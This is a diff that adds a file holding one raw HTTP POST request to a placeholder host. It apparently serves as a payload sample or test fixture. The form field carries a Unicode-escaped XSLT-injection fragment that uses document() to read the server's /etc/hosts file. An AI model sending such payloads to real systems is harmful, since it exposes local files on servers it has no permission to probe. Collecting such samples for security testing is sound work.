@@ -1,0 +1,7 @@
+POST /submit HTTP/1.1
+Host: demo.example.com
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 87
+Connection: close
+
+url=\u003Cxsl:for-each select=\u0022document(\u0027file:///etc/hosts\u0027)\u0022\u003E
